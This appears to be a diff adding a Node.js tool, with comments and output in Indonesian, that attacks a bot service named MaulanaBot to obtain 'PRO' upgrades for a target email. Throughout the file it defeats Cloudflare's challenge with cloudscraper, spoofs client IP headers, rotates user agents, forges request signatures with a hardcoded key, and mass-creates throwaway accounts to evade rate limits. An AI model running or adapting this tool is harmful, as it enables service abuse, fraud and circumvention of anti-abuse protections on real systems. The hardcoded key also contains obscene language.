@@ -1,0 +1,281 @@
+/*
+  Create: t.me/AwasPhpJir
+  RestApis: api.ikyyxd.my.id
+  Note: Update & Upgrade MemBypass JS Challenge Of IP Rate Limiting
+  
+  Join: https://whatsapp.com/channel/0029Vb8hiKd0gcfQDpEDdf2n
+*/
+
+const cloudscraper = require('cloudscraper');
+const readlineSync = require('readline-sync');
+const crypto = require('crypto');
+const fs = require('fs');
+
+const CONFIG = {
+    baseUrl: 'https://am.maulanabot.my.id',
+    secretKey: 'kontol_jangan_so_tau_ngentod_2636273', 
+    dbFile: 'accounts.json'
+};
+
+let GLOBAL_COOKIES = {};
+
+const USER_AGENTS = [
+    'Mozilla/5.0 (Linux; Android 10; K) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/139.0.0.0 Mobile Safari/537.36',
+    'Mozilla/5.0 (Linux; Android 11; SM-A515F) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/138.0.0.0 Mobile Safari/537.36',
+    'Mozilla/5.0 (Linux; Android 12; Pixel 6) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/137.0.0.0 Mobile Safari/537.36',
+    'Mozilla/5.0 (Linux; Android 13; SM-S908B) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/136.0.0.0 Mobile Safari/537.36'
+];
+
+function generateFakeIP() {
+    return `${Math.floor(Math.random() * 223) + 1}.${Math.floor(Math.random() * 255)}.${Math.floor(Math.random() * 255)}.${Math.floor(Math.random() * 255)}`;
+}
+
+async function makeRequest(method, url, payload = null, customHeaders = {}) {
+    const options = {
+        method: method,
+        uri: url,
+        json: true,
+        resolveWithFullResponse: true,
+        simple: false,
+        headers: {
+            ...customHeaders,
+            'Accept': '*/*',
+            'Accept-Language': 'id-ID,id;q=0.9,en-US;q=0.8,en;q=0.7'
+        }
+    };
+
+    if (payload && (method === 'POST' || method === 'PUT')) {
+        options.body = payload;
+        options.headers['Content-Type'] = 'application/json';
+    }
+
+    try {
+        const response = await cloudscraper(options);
+        
+        const setCookieHeader = response.headers['set-cookie'];
+        if (setCookieHeader) {
+            const cookiesArray = Array.isArray(setCookieHeader) ? setCookieHeader : [setCookieHeader];
+            cookiesArray.forEach(cookieStr => {
+                const parts = cookieStr.split(';')[0].split('=');
+                if (parts.length === 2) {
+                    GLOBAL_COOKIES[parts[0].trim()] = parts[1].trim();
+                }
+            });
+        }
+        
+        return response;
+    } catch (error) {
+        console.error(`[!] Cloudscraper Error: ${error.message}`);
+        throw error;
+    }
+}
+
+function getDynamicHeaders(payloadObj) {
+    const timestamp = Date.now().toString();
+    const payloadStr = JSON.stringify(payloadObj);
+    const fakeIP = generateFakeIP();
+    const randomUA = USER_AGENTS[Math.floor(Math.random() * USER_AGENTS.length)];
+    
+    const dataToHash = `${timestamp}:${payloadStr}:${CONFIG.secretKey}`;
+    const signature = crypto.createHash('sha256').update(dataToHash).digest('hex');
+    const fpHash = Math.abs(Math.floor(Math.random() * 1000000)).toString(16);
+
+    return {
+        'User-Agent': randomUA,
+        'Origin': CONFIG.baseUrl,
+        'Referer': `${CONFIG.baseUrl}/dashboard`,
+        'X-App-Timestamp': timestamp,
+        'X-App-Signature': signature,
+        'X-Device-Fingerprint': `fp_${fpHash}`,
+        'X-Forwarded-For': fakeIP,
+        'X-Real-IP': fakeIP,
+        'True-Client-IP': fakeIP,
+        'Cookie': Object.entries(GLOBAL_COOKIES)
+            .map(([key, value]) => `${key}=${value}`)
+            .join('; ')
+    };
+}
+
+function loadAccounts() {
+    try {
+        if (fs.existsSync(CONFIG.dbFile)) return JSON.parse(fs.readFileSync(CONFIG.dbFile, 'utf8'));
+    } catch (e) { console.warn('[!] Gagal membaca database lokal.'); }
+    return [];
+}
+
+function saveAccount(username, password) {
+    const accounts = loadAccounts();
+    const index = accounts.findIndex(a => a.username === username);
+    const newData = { username, password, createdAt: new Date().toISOString() };
+    
+    if (index !== -1) accounts[index] = newData;
+    else accounts.push(newData);
+    
+    fs.writeFileSync(CONFIG.dbFile, JSON.stringify(accounts, null, 2));
+}
+
+function findValidAccount() {
+    const accounts = loadAccounts();
+    return accounts.length > 0 ? accounts[accounts.length - 1] : null;
+}
+
+async function createNewOperatorSession() {
+    const randNum = crypto.randomBytes(3).toString('hex');
+    const username = `iky${randNum}@gmail.com`; 
+    const password = `ikyyxd_${crypto.randomBytes(2).toString('hex')}!`; 
+
+    console.log(`\n[*] Membuat sesi operator BARU:`);
+    console.log(`    Username: ${username}`);
+    console.log(`    Password: ${password}\n`);
+
+    GLOBAL_COOKIES = {};
+
+    console.log('[*] Inisialisasi Cloudflare (Bypassing via Cloudscraper)...');
+    await makeRequest('GET', CONFIG.baseUrl + '/');
+    await new Promise(r => setTimeout(r, 2000));
+    
+    if (!GLOBAL_COOKIES['cf_clearance']) {
+        throw new Error('Gagal menyelesaikan tantangan Cloudflare. IP mungkin terblokir permanen.');
+    }
+    console.log('[+] Cloudflare bypass berhasil! Cookie cf_clearance didapatkan.');
+
+    await makeRequest('POST', CONFIG.baseUrl + '/api/auth/register', 
+        { username, email: username, password }, 
+        getDynamicHeaders({ username, email: username, password })
+    );
+    console.log('[+] Registrasi berhasil!');
+    await new Promise(r => setTimeout(r, 1500));
+
+    console.log(`[*] Melakukan login...`);
+    const loginRes = await makeRequest('POST', CONFIG.baseUrl + '/api/auth/login', 
+        { email: username, password }, 
+        getDynamicHeaders({ email: username, password })
+    );
+    await new Promise(r => setTimeout(r, 1000));
+    
+    if (!GLOBAL_COOKIES['auth_token'] && loginRes.body?.status !== true) {
+        throw new Error('Gagal mendapatkan sesi valid untuk operator baru.');
+    }
+    
+    console.log('[+] Sesi operator baru siap digunakan!\n');
+    saveAccount(username, password);
+    return { username, password };
+}
+
+async function ensureOperatorLoggedIn() {
+    let account = findValidAccount();
+    
+    if (account) {
+        console.log(`[+] Menggunakan akun operator: ${account.username}`);
+        console.log(`[*] Refreshing sesi...`);
+        
+        try {
+            GLOBAL_COOKIES = {};
+            await makeRequest('GET', CONFIG.baseUrl + '/');
+            await new Promise(r => setTimeout(r, 1500));
+            
+            await makeRequest('POST', CONFIG.baseUrl + '/api/auth/login', 
+                { email: account.username, password: account.password }, 
+                getDynamicHeaders({ email: account.username, password: account.password })
+            );
+            await new Promise(r => setTimeout(r, 500));
+            
+            if (GLOBAL_COOKIES['auth_token']) {
+                console.log('[+] Sesi aktif dan valid.\n');
+                return account;
+            }
+            throw new Error('Sesi expired atau invalid.');
+        } catch (err) {
+            console.warn('[!] Sesi lama gagal. Rotating ke akun baru...\n');
+        }
+    }
+
+    return await createNewOperatorSession();
+}
+
+async function sendOobLinkWithRetry(targetEmail, maxRetries = 5) {
+    for (let attempt = 1; attempt <= maxRetries; attempt++) {
+        try {
+            console.log(`[*] Mengirim link OOB ke TARGET: ${targetEmail} (Percobaan ${attempt})`);
+            const payload = { email: targetEmail, website_url: '' };
+            
+            const res = await makeRequest('POST', CONFIG.baseUrl + '/api/send', payload, getDynamicHeaders(payload));
+            
+            if (!res.body?.success && !res.body?.status) {
+                const msg = res.body?.message || res.body?.msg || '';
+                if (msg.toLowerCase().includes('limit') || msg.toLowerCase().includes('batas') || msg.toLowerCase().includes('ip') || res.statusCode === 429) {
+                    console.warn(`[!] Terdeteksi LIMIT (IP/Akun). Melakukan rotasi...`);
+                    await createNewOperatorSession();
+                    continue; 
+                }
+                throw new Error(msg || 'Gagal mengirim link ke target.');
+            }
+            
+            console.log('[+] Link OOB berhasil dikirim ke target! Cek email target sekarang.\n');
+            return true; 
+            
+        } catch (err) {
+            if (err.message.includes('limit') || err.message.includes('403')) {
+                console.warn(`[!] Request ditolak. Melakukan rotasi akun & IP...`);
+                await createNewOperatorSession();
+                continue;
+            }
+            throw err; 
+        }
+    }
+    throw new Error('Gagal mengirim link setelah beberapa kali rotasi akun & IP.');
+}
+
+async function verifyOobLink(targetEmail, link) {
+    console.log(`[*] Memverifikasi link OOB untuk target...`);
+    const payload = { email: targetEmail, link, website_url: '' };
+    
+    const res = await makeRequest('POST', CONFIG.baseUrl + '/api/verify', payload, getDynamicHeaders(payload));
+    return res.body;
+}
+
+(async () => {
+    console.log('\n MaulanaBot Bypass Rate Limit\n');
+    
+    const targetEmail = process.argv[2];
+    if (!targetEmail) {
+        console.log(' Usage: node b2-v11.js <TARGET_EMAIL>');
+        process.exit(1);
+    }
+
+    while (true) {
+        try {
+            await ensureOperatorLoggedIn();
+            await sendOobLinkWithRetry(targetEmail);
+            
+            console.log(' Silakan buka email TARGET, salin link OOB, lalu paste di bawah:');
+            console.log('(Ketik "exit" atau "q" untuk menghentikan program)');
+            const oobLink = readlineSync.question(' Tempel Link OOB Target: ');
+            
+            if (!oobLink?.trim() || ['exit', 'q', 'quit'].includes(oobLink.trim().toLowerCase())) {
+                console.log('\n Program dihentikan oleh pengguna. Sampai jumpa! ');
+                break;
+            }
+
+            const result = await verifyOobLink(targetEmail, oobLink.trim());
+            
+            console.log('\n✅ HASIL VERIFIKASI TARGET:');
+            console.log(JSON.stringify(result, null, 2));
+
+            if (result.success === true || result.status === true) {
+                console.log('\n🎉 TARGET BERHASIL DIUPGRADE KE PRO!');
+                console.log(`Local ID Target: ${result.user?.users?.[0]?.localId || 'N/A'}\n`);
+            } else {
+                console.log('\n️ Verifikasi gagal:', result.message || result.msg, '\n');
+            }
+            
+            console.log('--------------------------------------------------');
+            console.log('Siap untuk proses berikutnya.\n');
+
+        } catch (error) {
+            console.error('\n❌ PROSES GAGAL:', error.message);
+            console.log('Mencoba kembali dalam 5 detik...\n');
+            await new Promise(r => setTimeout(r, 5000));
+        }
+    }
+})();
